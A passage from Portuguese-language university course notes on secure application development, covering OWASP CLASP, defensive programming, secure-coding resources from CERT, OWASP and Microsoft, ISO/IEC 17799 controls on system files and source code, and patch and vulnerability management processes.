+usuários CLASP exemplos específicos, com fácil entendimento, e relacionamento de causa e
+efeito sobre a codificação do programa e seu design, além de possíveis resultados de explo-
+ração de vulnerabilidades em serviços de segurança básicos como autorização, autenticação,
+confidencialidade, disponibilidade, responsabilização e não-repúdio.
+     Cada Use Case é composto pelo diagrama de arquitetura de componentes onde há des-
+crição de cada componente, assim como outro diagrama contendo o fluxo do processo rela-
+cionado com a segurança do software. A Figura 13 apresenta um ambiente computacional,
+composto de servidor de aplicação, banco de dados e quando utilizando cliente HTTP com o
+servidor web, para o qual é desenvolvido o caso de uso na Figura 14. Essa figura apresenta os
+passos relevantes para compreensão do Use Case, descritos a seguir:
+    1.   Inicialmente o cliente solicita autenticação para a filial. Office Branch;
+    2.   O cliente é autenticado por certificação digital via HTTPs;
+    3.   O cliente solicita uma aplicação específica utilizando HTTPS;
+    4.   O cliente é autorizado a executar o aplicativo;
+    5.   A página web solicita a execução de um objeto COM que está localizado em um ser-
+         vidor de aplicação local;
+    6.   Acesso ao objeto COM é autorizado;
+    7.   O objeto COM garante apenas os dados relevantes acessíveis/atualizados para o
+         cliente autorizado;
+    8.   A aplicação responde com os dados acessíveis e atualizados pela aplicação;
+    9.   O objeto COM solicita acesso e atualização para os dados localizados no SGBD local
+         para desenvolver funções de negócio específicas;
+    10. Acesso aos dados é autorizado fornecido às tabelas dos SGBDs locais são permitidos
+        para acesso web.
+
+
+
+
+                                                                                                28
+        >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+Figura 13: Arquitetura de Componente. Fonte: (OWASP, 2006).
+
+
+
+
+                                                                            29
+                          >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+                 Figura 14: Diagrama de Use Case do CLASP. Fonte: (OWASP, 2006).
+
+
+
+
+5.3 Codificação Segura e Programação Defensiva
+     Um programador profissional não é um curioso ou um praticante que aprendeu a progra-
+mar por conta própria e desenvolveu sua habilidade em poucos meses. São precisos muitos
+anos de prática combinadas com estudo, para que sejam desenvolvidas e aplicadas técnicas
+básicas e avançadas de programação em média e larga escala, capazes de produzir software
+
+
+                                                                                              30
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+sólido21, robusto e funcional. A maioria das técnicas gerais de boa programação (escrita de
+código) é descrita em livros como o de McConnel22 e o de Hunt e Thomas23. De outra forma,
+abordagens matemáticas à construção de software também são essenciais ao bom programa-
+dor, como descrita no livro de Abelson e Sussman24 e livros de estruturas de dados25.
+      Além da necessária formação em fundamentos de programação e engenharia de softwa-
+re, a velocidade com que evoluem os sistemas de computação e as interfaces com o usuário
+demanda a contínua produção de novas plataformas computacionais, linguagens e biblio-
+tecas de programação. Essas inovações tecnológicas são introduzidas a grande velocidade e
+junto com elas é introduzidas a maior parte das vulnerabilidades. Usar tais tecnologias deman-
+da que o programador mantenha-se constantemente atualizado nas técnicas específicas da
+plataforma26 e da linguagem de programação27 na qual desenvolve seu software. Esse é o seu
+nicho de trabalho e para tal é preciso ter acesso constante à documentação sobre a plataforma
+e linguagens de uso, como disponíveis nos sítios da Microsoft, da Oracle e da IBM.
+     Não obstante, demande-se do programador boa formação conceitual, postura de enge-
+nheiro de software, além de conhecimento constantemente atualizado da plataforma e lin-
+guagem de programação que usa, isso não é suficiente para a produção de código seguro
+na atualidade. O crime organizado cada vez mais reconhece o potencial de lucratividade no
+ataque a sistemas informatizados e está constantemente explorando suas vulnerabilidades,
+seja em empresas públicas e privadas. Tal situação exige a adoção de uma série de técnicas
+ainda pouco conhecidas e pouco empregadas, inclusive em universidades de todo o mundo,
+agregadas sob as denominações de codificação segura ou programação defensiva. A principal
+técnica da programação defensiva, da mesma forma que na direção defensiva, consiste em
+sempre desconfiar dos outros agentes com os quais se interage. No caso da programação o có-
+digo que o programador seguro desenvolve jamais deve assumir que um determinado usuário
+vai enviar para o programa os dados no formato esperado, nem assumir que uma rotina que
+foi chamada pelo seu código vai produzir os resultados exatamente da forma como esperado.
+Faz-se necessário que o código verifique a consistência e completude de praticamente todos
+os dados manipulados. Tal abordagem cria uma estrutura de programação compartimentali-
+zada, produzindo o mesmo efeito de uma defesa em profundidade.
+     Em suma, um programador de aplicações que serão usadas em ambiente de alta exposi-
+ção necessita ter boa formação conceitual, manter-se atualizado na plataforma e linguagem
+de programação empregadas e adotar práticas de codificação segura e programação defen-
+siva. Por fim, também necessita atuar em uma organização que empregue um processo de
+desenvolvimento de software seguro, para que os recursos necessários ao emprego dessas
+técnicas sejam alocados ao projeto desde suas primeiras etapas.
+     Há hoje na Internet uma variada lista de sítios que ofertam muitas informações sobre co-
+dificação segura, dentre as quais se destacam o CERT, a OWASP e a Microsoft.
+
+
+      21 Veja uma apresentação do livro Solid Software, de Pfleeger, Hatton e Howell, em http://www.
+         pearsonhighered.com/educator/product/Solid-Software/9780130912985.page.
+      22 Veja uma apresentação do livro Code Complete, de David de McConnel em http://cc2e.com/
+      23 Veja uma apresentação do livro The Pragmatic Programmer, de Hunt e Thomas, em http://
+         en.wikipedia.org/wiki/The_Pragmatic_Programmer
+      24 Disponível online em http://mitpress.mit.edu/sicp/full-text/book/book.html.
+      25 Veja uma breve conceituação em http://pt.wikipedia.org/wiki/Estrutura_de_dados.
+      26 São exemplos de plataformas computacionais usadas na atualidade para desenvolver aplica-
+         tivos, seja no sistema operacional Linux, Windows e MacOS: Java JEE, Microsoft .NET e Oracle.
+         Muitas são as plataformas de programação em computadores móveis, como Symbiam, Java-
+         FX, Android, Windows Móbile. Também se faz necessário compreender que existem diversos
+         modelos de navegadores web, como Firefox, Internet Explorer, Chrome, Opera, e para cada um
+         apresentam-se diferentes formas de desenvolver software.
+      27 Além do inevitável conhecimento da linguagem SQL para programação dos bancos de dados,
+         são exemplos de linguagens de programação usadas na atualidade, para o desenvolvimento
+         de aplicações na web: Java+JSP+JSF, JavaScript+Ajax, PhP, C#, VB.NET, Python, Ruby, Perl etc.
+         São linguagens de formatação comumente necessárias ao desenvolvimento de aplicações web:
+         HTML, CSS (folhas de estilo), além de vários dialetos da XML.
+
+
+                                                                                                         31
+                              >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+5.3.1 Codificação segura no CERT
+    O CERT Secure Coding Initiative28 é uma iniciativa a universidade de Carnegie Mellon finan-
+ciada pelo governo dos EUA, que define, dentre outros aspectos:
+    •    padrões de codificação segura para as linguagens C, C++ e Java;
+    •     padrões internacionais para codificação segura;
+    •     laboratório para avaliação de conformidade em codificação segura;
+    •     ferramentas de software que realizam análise estática de código; e
+    •     processo de desenvolvimento de software seguro TSP-C.
+
+
+
+5.3.2 Codificação segura no OWASP
+     O OWASP oferece, além do arcabouço de processo CLASP já apresentado, uma série de
+informações e ferramentas em temas como:
+     •  Princípios de codificação segura;
+    •     Bibliotecas de programação segura, envolvendo aspectos como validação de HTML e
+          CSS em várias linguagens de programação;
+    •     Guia de revisão de código para identificar vulnerabilidades de estouro de buffers, injeção
+          de código (SQL, XPATH e LDAP), validação de dados, cross-site scripting, cross-site request
+          forgery, logging issues, integridade de sessões e condições de corrida (race conditions);
+    •     Melhores práticas de codificação segura e guias em linguagens e plataformas .NET,
+          Ruby on Rails, Java, ASP, PHP, C, C++, MySQL, Flash, Ajax e Web Services;
+    •     Exemplos de como relatar vulnerabilidades encontradas;
+    •     Guia de teste de software para segurança;
+    •     Ferramenta WebGoat29, que é uma aplicação Web gratuita e de código aberto, escrita
+          em Java e deliberadamente construída com várias vulnerabilidades. A interface de
+          WebGoat é mostrada na Figura 15, e a ferramenta pode ser baixada e instalada na
+          Intranet de uma organização e usada para ensino e aprendizagem de técnicas de ata-
+          que e defesa, por meio da exploração e reparo de vulnerabilidades como:
+          ––   Cross-site Scripting (XSS);
+          ––   Vulnerabilidades no controle de acesso;
+          ––   Vulnerabilidades na segurança de threads;
+          ––   Manipulação de campos de formulário escondidos;
+          ––   Manipulação de parâmetros HTTP;
+          ––   Manipulação de cookies de sessão fracos;
+          ––   SQL injection;
+          ––   Autenticação com falhas; e
+          ––   Comentários HTML.
+
+
+
+
+        28 Ver o sítio do CERT em http://www.cert.org/secure-coding/.
+        29 Ver página http://www.owasp.org/index.php/Category:OWASP_WebGoat_Project
+
+
+                                                                                                        32
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+    Figura 15: Página do WebGoat contendo orientações sobre como hackear a própria aplicação.
+
+
+•      Ferramenta WebScarab30, cuja interface é apresentada na Figura 16, e que consiste
+       basicamente em um Proxy, que se coloca como intermediário entre um servidor web
+       e um navegador web. Ao se interpor entre ambos, captura e manipula pedidos e res-
+       postas no protocolo http, permitindo a análise do comportamento de aplicações web
+       e a preparação de ataques a uma aplicação.
+
+
+
+
+    30 Ver mais detalhes sobre o WebScarab em http://www.owasp.org/index.php/Category:OWASP_
+       WebScarab_Project
+
+
+                                                                                                33
+                             >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+Figura 16: Interface do proxy WebScarab, mostrando detalhes de pedidos e respostas HTTP, além da estru-
+                                         tura do sítio analisado.
+
+
+
+     Uma boa parte dos materiais desenvolvidos pela OWASP é feito para apoiar a execução
+de treinamentos.
+
+
+
+5.3.3 Codificação segura na Microsoft
+     No âmbito do SDL a Microsoft oferece várias ferramentas gratuitas para apoio à codifica-
+ção segura em sua plataforma, bem como outras que suportam fases anteriores e posteriores
+do ciclo de desenvolvimento. Algumas dessas ferramentas são:
+     •   Threat Modeling Tool31, ferramenta usada no desenho de arquiteturas seguras, inde-
+         pendente de plataforma, e com interface amena ao uso por leigos;
+    •     Code Analysis for C/C++, usada para análise estática de código nas linguagens C e C++;
+    •     Microsoft Code Analysis Tool .NET, para analisar aplicações web do framework .NET e
+          detectar possíveis vulnerabilidades a ataques de injeção e XSS, entre outros;
+    •     Biblioteca anti-XSS, para evitar ataques de Cross-Site Scripting.
+
+
+
+5.4 A segurança de aplicações na gestão da segurança da
+informação
+     De forma mais abrangente que as abordagens SDL e OWASP, anteriormente descritas, a
+norma ISO/IEC 17799:2005 apresenta, em sua seção 12, uma lista de recomendações de prá-
+ticas relacionadas à segurança na aquisição, desenvolvimento e manutenção de sistemas de
+informação. A maioria dessas recomendações é relacionada com a busca por software seguro.
+Dois desses aspectos são abordados no restante desse texto: a segurança dos arquivos do sis-
+tema e a gestão de vulnerabilidades técnicas.
+
+
+
+
+        31 Veja um vídeo de demonstração da ferramenta de modelagem de ameaças da Microsoft em
+           http://www.microsoft.com/security/sdl/video/VideoPlayer.aspx?t=SDL+Threat+Modeling+To
+           ol.
+
+
+                                                                                                          34
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+6. Segurança dos Arquivos do Sistema
+     O funcionamento de um sistema computacional é predominantemente definido pelo sof-
+tware e demais arquivos de dados que nele residem. Os outros fatores determinantes são as
+entradas de dados efetuadas pelos usuários e através de redes de computadores. Sendo os ar-
+quivos tão importantes para a manutenção do correto funcionamento dos computadores, torna-
+-se clara a necessidade de protegê-los. De acordo com a ISO/IEC 17799:2005, deve-se garantir a
+segurança dos arquivos de sistema. Sobretudo, deve-se ter uma forma de controle de acessos
+(Fernandes, 2010b) aos arquivos do sistema e aos códigos fontes dos software nele executados.
+   Um conjunto de diretrizes com procedimentos para a instalação de software e dados em
+ambiente operacional são apresentados na ISO/IEC 17799, dentre essas tem-se que:
+   •   a atualização do software operacional, de aplicativos e de bibliotecas de programas deve
+       ser executada somente por administradores treinados e com autorização gerencial;
+    •    sistemas operacionais somente contenham código executável e aprovado. Não de-
+         vem conter software em desenvolvimento;
+    •    sistemas operacionais e aplicativos somente sejam implementados após testes ex-
+         tensivos e bem-sucedidos;
+    •    um sistema de controle de configuração seja utilizado para manter controle da imple-
+         mentação do software assim como da documentação do sistema;
+    •    uma estratégia de retorno às condições anteriores seja disponibilizada antes que mu-
+         danças sejam implementadas no sistema;
+    •    um registro de auditoria seja mantido para todas as atualizações das bibliotecas dos
+         programas operacionais;
+    •    versões anteriores dos softwares aplicativos sejam mantidas como medida de contingência;
+    •    versões antigas de software sejam arquivadas, junto com todas as informações e parâ-
+         metros requeridos, procedimentos, detalhes de configurações e software de suporte
+         durante um prazo igual ao prazo de retenção dos dados.
+
+
+
+6.1 Proteção dos dados para teste de sistema
+      O ambiente de teste deve ser planejado com o intuito de garantir que os dados de testes
+sejam selecionados com cuidado, devendo-se evitar o uso de bancos de dados operacionais que
+contenham informações de natureza pessoal ou qualquer outra informação considerada sen-
+sível. Caso seja utilizado esse tipo de informação, os detalhes e conteúdo sensível devem ser
+removidos ou modificados de forma a evitar reconhecimento antes do seu uso (ISO/IEC 17799).
+    Um conjunto de diretrizes é apresentado para a proteção de dados em ambiente de teste,
+dentre esses tem-se (ISO/IEC 17799):
+    •    os procedimentos de controle de acesso, implementados nos aplicativos de sistema
+         em ambiente operacional, sejam também aplicados aos aplicativos de sistema em
+         ambiente de teste;
+    •    seja obtida autorização cada vez que for utilizada uma cópia da informação operacio-
+         nal para uso de um aplicativo em teste;
+    •    a informação operacional seja apagada do aplicativo em teste imediatamente após
+         completar o teste;
+    •    a cópia e o uso de informação operacional sejam registrados de forma a prover uma
+         trilha para auditoria.
+
+
+
+
+                                                                                                    35
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+6.2 Controle de acesso ao código-fonte de programa
+     É importante o controle de acesso ao código-fonte dos programas e dos itens associados
+(como desenhos, especificações, planos de verificação e de validação), com a finalidade de pre-
+venir a introdução de funcionalidade não autorizada e para evitar mudanças não intencionais.
+Para os códigos-fonte de programas, esse controle pode ser obtido com a guarda centralizada
+do código, de preferência utilizando bibliotecas de programa-fonte.
+     Algumas diretrizes de orientações para o controle de acesso às bibliotecas de programa-
+-fonte, com a finalidade de reduzir o risco de corrupção de programas de computador são
+apresentadas na ISO/IEC 17799, dentre essas tem-se:
+     •   evitar manter as bibliotecas de programa-fonte no mesmo ambiente dos sistemas
+         operacionais;
+    •    seja implementado o controle do código-fonte de programa e das bibliotecas de pro-
+         grama-fonte, conforme procedimentos estabelecidos;
+    •    o pessoal de suporte não tenha acesso irrestrito às bibliotecas de programa-fonte;
+    •    a atualização das bibliotecas de programa-fonte e itens associados e a entrega de
+         fontes de programas a programadores seja apenas efetuada após o recebimento da
+         autorização pertinente;
+    •    as listagens dos programas sejam mantidas em um ambiente seguro;
+    •    seja mantido um registro de auditoria de todos os acessos ao código-fonte de programa.
+
+    A profissão de TI mais comumente associada com a proteção e guarda de arquivos são os
+gerentes de configuração de sistemas. Veja, por exemplo, a definição da disciplina de gerência
+de configuração em IEEE Computer Society (2004).
+
+
+
+
+                                                                                                  36
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+7. Gestão de Vulnerabilidades Técnicas
+     Uma vulnerabilidade é uma fraqueza que pode ser explorada no sistema, enquanto que
+o patch é a resposta a uma vulnerabilidade. O patch tende a eliminar uma ou mais vulnerabi-
+lidades (White 2006).
+      Segundo Schneier (2000), o ciclo de vida de uma vulnerabilidade é composto por cinco
+fases distintas (Figura 17). A Fase 1 ocorre antes da vulnerabilidade ser descoberta. Nessa fase
+a vulnerabilidade existe, mas ainda não foi explorada. A Fase 2 ocorre depois da vulnerabilida-
+de ser descoberta, mas antes de ela ser divulgada. Nesse momento algumas pessoas sabem
+que a vulnerabilidade existe, mas ainda não sabem como eliminá-la. Durante essa fase, no-
+tícias sobre a vulnerabilidade podem ser divulgadas. A Fase 3 ocorre após a vulnerabilidade
+ser anunciada. Nessa fase o risco aumenta bastante, uma vez que mais pessoas conhecem a
+vulnerabilidade e, sabendo quem a tem, podem explorá-la. Na fase 4 a exploração da vulnera-
+bilidade é automatizada por meio de ferramentas de ataque. Essas ferramentas são divulgadas
+e o risco de ataque cresce exponencialmente. Finalmente o fabricante emite um patch para a
+vulnerabilidade, e começa a Fase 5, a partir das quais os administradores de sistemas instalam
+os patches, reduzindo o risco global de exploração da vulnerabilidade.
+
+
+
+
+         Figura 17: ciclo de vida de uma Vulnerabilidade. Fonte: adaptado de Schneier (2000).
+
+
+    O tempo de cada fase pode variar, dependendo do caso e a Figura 17 é apenas uma re-
+presentação abstrata do ciclo. O fabricante pode liberar um patch rapidamente, mudando os
+tempos do ciclo de vida, assim como outros eventos podem ocorrer durante o ciclo de vida da
+vulnerabilidade.
+     Para solucionar o problema de vulnerabilidades, os fabricantes do software lançam os pa-
+tches. Porém os próprios patches podem trazer problemas, tais como os citados por Navajas
+(2009): quantidade excessiva de patches para distribuir e testar; processo complexo de apli-
+cação dos patches ; dificuldades na obtenção dos patches; patches que introduzem comporta-
+mento instável no sistema.
+
+
+
+
+                                                                                                   37
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+7.1 Procedimentos para a Gestão de Vulnerabilidade
+     Gerenciamento de Vulnerabilidade é o processo de identificar, monitorar e responder à
+vulnerabilidade (White, 2006). Segundo a ISO/IEC 17799:2005, a gestão de vulnerabilidades
+tem como objetivo reduzir sistematicamente os riscos resultantes da exploração de vulnerabi-
+lidades técnicas conhecidas.
+    A ISO/IEC 17799:2005 apresenta um conjunto de diretrizes para uma efetiva gestão de
+vulnerabilidade, tais como:
+    •   que a organização deve definir e estabelecer as funções e responsabilidades associa-
+        das à gestão de vulnerabilidades técnicas, incluindo o monitoramento de vulnerabili-
+        dades, a análise/avaliação de riscos de vulnerabilidades, patches, o acompanhamento
+        dos ativos e qualquer coordenação de responsabilidades requerida;
+    •   que os recursos de informação a serem usados para identificar vulnerabilidades téc-
+        nicas relevantes e para manter a conscientização sobre eles sejam identificados, para
+        softwares e outras tecnologias;
+    •   que seja definido um prazo junto aos fornecedores e aos administradores de sistemas
+        para a reação às notificações de potenciais vulnerabilidades técnicas relevantes;
+    •   que uma vez que uma vulnerabilidade técnica potencial tenha sido identificada, con-
+        vém que a organização avalie os riscos associados e as ações a serem tomadas; tais
+        ações podem requerer o uso de patches nos sistemas vulneráveis e/ou a aplicação de
+        outros controles;
+    •   que dependendo da urgência exigida para tratar uma vulnerabilidade técnica, con-
+        vém que a ação tomada esteja de acordo com os controles relacionados com a gestão
+        de mudanças ou que sejam seguidos os procedimentos de resposta a incidentes de
+        segurança da informação;
+    •   que se um patch for disponibilizado, convém que sejam avaliados os riscos associados
+        à sua instalação ;
+    •   que patches sejam testados e avaliados antes de serem instalados, para assegurar a
+        efetividade e não tragam efeitos que não possam ser tolerados. Quando não exis-
+        tir a disponibilidade de um patch, convém considerar o uso de outros controles, tais
+        como: a desativação de serviços ou potencialidades relacionadas à vulnerabilidade; o
+        aumento da conscientização sobre a vulnerabilidade;
+    •   que seja mantido um registro de auditoria de todos os procedimentos realizados na
+        gestão de vulnerabilidades;
+    •   que com a finalidade de assegurar a eficácia e a eficiência, convém que seja monitora-
+        do e avaliado regularmente o processo de gestão de vulnerabilidades técnicas;
+    •   que sejam abordados em primeiro lugar os sistemas com altos riscos.
+
+    Empresas que desenvolvem software têm seus próprios processos de gerenciamento de
+patchs, dentre esses destacam-se: o Processo de Gerenciamento de Atualizações da Microsoft
+(Microsoft, 2007), o da Ecora (Carpenter 2009) e o da Computer Associates -- CA (Cadden 2007).
+Os dois primeiros são brevemente descritos a seguir.
+
+
+
+7.2 Processo de Gerenciamento de Atualizações da
+Microsoft
+    Visando uniformizar o processo de aplicação de patches e reduzir a conotação negativa do
+termo patch, que significa remendo, bem como também visando integrar processos de geren-
+ciamento de configuração, de mudanças, de releases, e mesmo de monitoramento, a Microsoft
+passou a adotar nos últimos anos o termo Update Management (Gerenciamento de Atualiza-
+ções). O processo de Gerenciamento de Atualizações da Microsoft, também preparado para ser
+empregado em organizações que desenvolvem e mantêm sistemas para plataforma Windows,
+
+
+
+                                                                                                 38
+                                >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+é um sofisticado processo de gerenciamento baseado em quarto etapas, apresentadas na Fi-
+gura 18 (Microsoft, 2007), que são:
+    1.     Analisar: análise dos ativos do ambiente de produção, ameaças e vulnerabilidades e
+           se a organização tem condições para responder às atualizações;
+    2.     Identificar: definir novas atualizações de software de maneira confiável, determinar as
+           importantes para o ambiente de produção e se são mudanças normais ou de emer-
+           gência. Nessa etapa existe um conjunto de prioridades para serem identificadas;
+    3.     Avaliar e Planejar: tomada de decisão sobre a distribuição da atualização, teste da
+           atualização em ambiente semelhante ao de produção são realizados para análise de
+           impacto em sistemas críticos para o negócio da empresa;
+    4.     Implementar. Nessa fase são implementadas as atualizações aprovadas na fase anterior.
+
+
+
+
+         Figura 18: Modelo de Gerenciamento de Atualizações da Microsoft. Fonte: (Microsoft, 2007).
+
+
+
+     Na vida real, o processo de gerenciamento de atualizações ofertado pela Microsoft aos seus
+clientes é bem mais complexo, e pode ser estudado em detalhes a partir do endereço http://te-
+chnet.microsoft.com/en-us/updatemanagement/default. No sítio há recursos e modelos de ge-
+renciamento de atualizações orientados para organizações de pequeno, médio e grande porte.
+
+
+
+
+                                                                                                      39
+                             >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+7.3 Gerenciamento de Patch Ecora
+    A Ecora trata o gerenciamento de patch não como evento, mas sim como um processo
+que tem um ciclo de vida, como apresentado na Figura 19. As seis etapas desse processo são
+(CARPENTER, 2009):
+    1.   Descobrir: descobrir os ativos da rede e sua categorização;
+    2.   Analisar: determinação dos patches a serem distribuídos e definição da política bas;
+    3.   Pesquisar e testar: descobrir os patches ausentes. Análise dos riscos dos patches au-
+         sentes;
+    4.   Remediar: remediar as vulnerabilidades encontradas com a atualização dos sistemas.
+         Distribuição dos patche;
+    5.   Rede de Segurança: está relacionada com a capacidade de desinstalação de um pa-
+         tch, caso seja necessário;
+    6.   Relatar: Verificação da implementação dos patches.
+
+
+
+
+         Figura 19: Ciclo de Vida de Gerenciamento de Patch da Ecora. Fonte: (Carpenter, 2009).
+
+
+     Navajas (2009) faz uma revisão bibliográfica acerca de Gerenciamento de Atualizações
+(patches), propondo um resumo das melhores práticas que podem ser aplicáveis a organiza-
+ções públicas.
+
+
+
+
+                                                                                                  40
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+8 Conclusões
+     Esse texto apresentou, de forma introdutória, um substancial conjunto de aspectos rela-
+cionados ao desenvolvimento de aplicações computacionais robustas e seguras, que resistem
+a ataques de hackers e usuários maliciosos, especialmente àqueles presentes no ambiente In-
+ternet/Web. A partir do conceito de software e seu processo de desenvolvimento, demonstra-
+-se que os problemas de segurança em software, especialmente o software web, constituem-se
+em grande fator de risco aos sistemas de informação das organizações. O texto demonstra que
+são insuficientes o nível de conhecimento atual do plantel de desenvolvedores de software
+que temos no mercado, bem como os processos de desenvolvimento de software pré-existen-
+tes nas organizações produtoras de software. Mostra-se necessário melhorar os processos de
+software existentes, por meio de introdução de práticas como as propostas pelo OWASP e pela
+Microsoft. Esses processos visam, inclusive, introduzir técnicas de codificação segura, essen-
+ciais à robustez dos sistemas. Por fim, o texto aborda elementos complementares da norma
+ISO/IEC, relacionados com aplicações seguras, e que devem ser observados, sobretudo, pelos
+gerentes de sistemas.
+
+
+
+
+                                                                                                 41
+                       >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+Referências Bibliográficas
+   BASTOS, Leandro Rito. Inclusão de Segurança no Processo de Desenvolvimento de Apli-
+        cações web: um estudo de cenário e possibilidades no Banco Central do Brasil.
+        Monografia do curso de Especialização em Ciência da Computação: Gestão da
+        Segurança da Informação e Comunicações. (2010). Universidade de Brasília.
+   BRAZ, Fabricio. Segurança de Aplicações. Especialização em Ciência da Computação:
+         Gestão da Segurança da Informação e Comunicações. Universidade de Brasília,
+         2008.
+   CADDEN, Raymond Cadden. A Best Practice Approach to Implementing a Proactive Patch
+        Management Strategy (2007). Disponível em: http://www.ca.com/files/whitepa-
+        pers/patch_mgmt_wp.pdf. Último Acesso em Janeiro de 2011.
+   CARPENTER,     Scott.    Patch    Management       for  the    Real   World    –
+        A Managers Guide. (2009) Disponível em: http://www.ecora.com/ecora/whitepa-
+        pers/register/IDRS_patchManagement.asp. Último Acesso em Janeiro de 2011.
+   CHRISTEY, Steve .Top 25 Most Dangerous Software Errors. Disponível em http://cwe.mitre.
+         org/top25/. Último Acesso em Dezembro de 2010.
+   DHS - Department of Homeland Security. Security in the Software Lifecycle. 2006. Dispo-
+         nível em: https://buildsecurityin.us-cert.gov. Acessado em: novembro/2010.
+   FERNANDES, Jorge H. C. GSIC050: Sistemas, Informação e Comunicação. Notas de aula
+        do CEGSIC 2009-2011. Brasília: Departamento de Ciência da Computação do Ins-
+        tituto de Ciências Exatas da Universidade de Brasília. 51pp. Maio de 2010.
+   FERNANDES, Jorge H. C. GSIC211: Controle de Acessos. Notas de aula do CEGSIC 2009-
+        2011. Brasília: Departamento de Ciência da Computação do Instituto de Ciências
+        Exatas da Universidade de Brasília. 32pp. Maio de 2010.
+   HIBERNATE. Relational Persistence for Java and .NET .Disponível em: http://www.hiberna-
+        te.org/ . Último Acesso em Janeiro de 2011.
+   HOWARD, Michael e LIPNER, Steve. The Security Development Lifecycle – SDL: A Process
+       for Developing Demonstrably More Secure Software. EUA: Microsoft Press. 2006.
+   ISO/IEC. ISO/IEC 17799 – Tecnologia da Informação – Técnicas de Segurança – Código de
+         Prática para a Gestão de Segurança da Informação. Segunda Edição, 2005.
+   JUNIOR, Armando Gonçalves da Sila. Cross-Site Scripting: Uma Análise Prática. Mono-
+        grafia do Curso de Bacharelado em Ciência da Computação (2009). Universidade
+        Federal de Pernambuco.
+   LIPNER, Steve e HOWARD, Michael. O ciclo de vida do desenvolvimento da segurança de
+         computação confiável. 2005. Disponível em: http://msdn.microsoft.com/pt-br/
+         library/ms995349.aspx . Úlitmo acesso em Janeiro de 2011.
+   MICROSOFT. Microsoft Security Development Lifecycle: Web-Site. Disponível http://
+        www.microsoft.com/security/sdl/. Último acesso em Janeiro de 2011.
+   MICROSOFT. Introduction to Update Management Process. 2007. Disponível: http://te-
+        chnet.microsoft.com/en-us/library/cc700845.aspx. Último acesso em Janeiro de
+        2011.
+   NAVAJAS, Renato. Uma Proposta de Gerenciamento de Atualizações de Segurança
+        (patches). Monografia do curso de Especialização em Ciência da Computação:
+        Gestão da Segurança da Informação e Comunicações. (2010). Universidade de
+        Brasília.
+   OWASP. OWASP Top 10: The Ten Most Critical Web Application Security Risk. 2010. Dispo-
+        nível em: http://www.owasp.org/index.php/Category:OWASP_Top_Ten_Project.
+        Último acesso em janeiro de 2011.
+
+
+
+                                                                                             42
+                     >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+OWASP. CLASP Project. Disponível em: http://www.owasp.org/index.php/
+     Category:OWASP_CLASP_Project. Último acesso em janeiro de 2011.
+OSVDB. Disponível em: http://osvdb.org/. Último Acesso em Janeiro de 2011.
+ORACLE. Enterprise JavaBeans Technology. Disponível em: http://www.oracle.com/tech-
+     network/java/index-jsp-140203.html. Último Acesso em Janeiro de 2011.
+PAIVA, Alan e MEDEIROS, Indiana Belianka Kosloski. Uma abordagem de caso de inte-
+       gração entre os processos de Tratamento de Incidentes de Segurança Computa-
+       cionais e Desenvolvimento de Software. Monografia de especialização. Brasília:
+       Departamento de Ciência da Computação da Universidade de Brasília. 2008.
+PRESSMAN, Roger S. Engenharia de Software. Sexta Edição. São Paulo; MacGraw-Hill.
+     2006.
+SANS. SANS 2009: The Top Cyber Security Risks. Disponível em: http://www.sans.org/top-
+      -cyber-security-risks/. Último acesso em Janeiro de 2011.
+SCHNEIER, Bruce. Full Disclosure and the Window of Exposure. Crypto-Gram Newslet-
+     ter. Disponível em: http://www.schneier.com/crypto-gram-0009.html#1. Último
+     Acesso em Janeiro de 2011.
+SCOTT, Kendall. Processo Unificado Explicado. São Paulo: Bookman. 2003.
+SOMMERVILLE, Ian. Engenharia de Software. São Paulo: Pearson Addison Wesley. Sexta
+    Edição. 2005.
+STAIR, Ralph; REYNOLDS, George. Princípios de Sistemas de Informação. Editora: cenga-
+       ge Learning. Sexta Edição 2006.
+IEEE Computer Society. Guide to the Software Engineering Body of Knowledge (SWE-
+      BOK). Disponível: www.swebok.org. Último Acesso em Janeiro de 2011.
+WHITE, S. D. D. Limiting Vulnerability Exposure through effective Patch Management: thre-
+     at mitigation through vulnerability remediation. Dissertação de mestrado do de-
+     partamento de Ciência da COmputação da Rhodes University. Disponível: http://
+     singe.za.net/masters/thesis/Dominic%20White%20-%20MSc%20-%20Patch%20
+     Management.pdf. Último acesso em Janeiro de 2011.
+
+
+
+
+                                                                                            43
+
